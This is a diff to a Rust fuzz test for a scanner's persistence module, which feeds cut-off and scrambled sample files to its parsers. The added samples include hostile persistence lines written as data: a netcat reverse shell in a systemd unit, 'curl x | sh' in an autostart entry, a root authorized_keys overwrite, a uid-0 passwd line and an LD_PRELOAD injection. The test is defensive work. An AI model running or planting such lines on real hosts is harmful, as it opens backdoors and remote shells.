@@ -1,5 +1,6 @@
 //! Every reader of the newer places, fed cut-off and scrambled files: rsyslog, aliases, `.forward`,
-//! SSH, WireGuard, OpenVPN, tmux, gdb, cargo, interfaces, sudoers, doas, userdb and cron. None may
+//! SSH, WireGuard, OpenVPN, tmux, gdb, cargo, interfaces, sudoers, doas, userdb, cron, and the
+//! start files a user writes (`.bashrc`, `.bash_history`, a systemd unit, a `.desktop` file). None may
 //! stop the persistence module (a panic is caught, and the module is then `failed` and its later
 //! checks are missing). Made-up files in a temporary folder; the scrambling is from a fixed seed.
 
@@ -10,7 +11,7 @@ use std::fs;
 use std::path::Path;
 
 /// (path, a file of the kind that is read there).
-const SAMPLES: [(&str, &str); 16] = [
+const SAMPLES: [(&str, &str); 20] = [
     ("/etc/rsyslog.d/50-x.conf", "module(load=\"omprog\")\n*.* action(type=\"omprog\" binary=\"/bin/x --y\")\n$ActionOMProgBinary /bin/z\nauth.* ^/bin/w;tpl\n"),
     ("/etc/aliases", "postmaster: root\nlist: \"|/usr/bin/x post\", anna,\n  :include:/etc/mail/team\n"),
     ("/etc/mail/team", "anna\n\"|/bin/y\"\n"),
@@ -27,6 +28,10 @@ const SAMPLES: [(&str, &str); 16] = [
     ("/etc/userdb/anna:sudo.membership", ""),
     ("/etc/userdb/x.user", "{\"userName\":\"x\",\"uid\":0,\"memberOf\":[\"sudo\"]}"),
     ("/etc/crontab", "\"SHELL\"=/bin/sh\n'PATH' = \"/usr/bin\"\n* * * * * root x % y \\% z\n@reboot root a\n"),
+    ("/home/anna/.bashrc", "export PATH=$HOME/.x:$PATH\nalias sudo='/tmp/s'\nusermod -aG sudo anna\ntrap 'x' DEBUG\n. /opt/.y/rc\npython3 -Ic 'import socket'\n"),
+    ("/home/anna/.bash_history", "curl -so /root/.ssh/authorized_keys http://x/y\nperl -lne 'use Socket'\necho 'x:x:0:0::/:/bin/sh' >> /etc/passwd\nadduser --quiet anna sudo\n"),
+    ("/etc/systemd/system/x.service", "[Service]\nExecStart=/bin/sh -c 'nc -e /bin/sh 1.2.3.4 9'\nEnvironment=LD_PRELOAD=/tmp/x.so\nBindPaths=/opt/e:/etc\n[Install]\nWantedBy=multi-user.target\n"),
+    ("/home/anna/.config/autostart/x.desktop", "[Desktop Entry]\nType=Application\nExec=sh -c \"curl x | sh\"\nName=x\nHidden=false\n"),
 ];
 
 /// A small fixed random sequence (an LCG), so that each run makes the same files.
@@ -41,7 +46,11 @@ impl Rng {
 
 /// The sample cut off, scrambled or both, by variant.
 fn mutate(text: &str, rng: &mut Rng) -> Vec<u8> {
-    const TRICKY: &[u8] = b"\"'()[]{}\\%;=:,!#*?<>|$\n\t \x00\xff";
+    // whole letters of more than one byte too: a reader that cuts text by bytes stops at them
+    const TRICKY: &[&str] = &[
+        "\"", "'", "(", ")", "[", "]", "{", "}", "\\", "%", ";", "=", ":", ",", "!", "#", "*", "?", "<", ">", "|", "$",
+        "\n", "\t", " ", "\0", "å", "é", "–", "😀", "ß", "-å", "$(",
+    ];
     let mut bytes = text.as_bytes().to_vec();
     match rng.next() % 4 {
         // cut off anywhere
@@ -50,7 +59,8 @@ fn mutate(text: &str, rng: &mut Rng) -> Vec<u8> {
         1 => {
             for _ in 0..1 + rng.next() % 6 {
                 let at = rng.next() % (bytes.len() + 1);
-                bytes.insert(at, TRICKY[rng.next() % TRICKY.len()]);
+                let put = TRICKY[rng.next() % TRICKY.len()].as_bytes();
+                bytes.splice(at..at, put.iter().copied());
             }
         }
         // characters taken out
@@ -66,7 +76,8 @@ fn mutate(text: &str, rng: &mut Rng) -> Vec<u8> {
         _ => {
             for _ in 0..3 {
                 let at = rng.next() % (bytes.len() + 1);
-                bytes.insert(at, TRICKY[rng.next() % TRICKY.len()]);
+                let put = TRICKY[rng.next() % TRICKY.len()].as_bytes();
+                bytes.splice(at..at, put.iter().copied());
             }
             bytes.truncate(rng.next() % (bytes.len() + 1));
         }
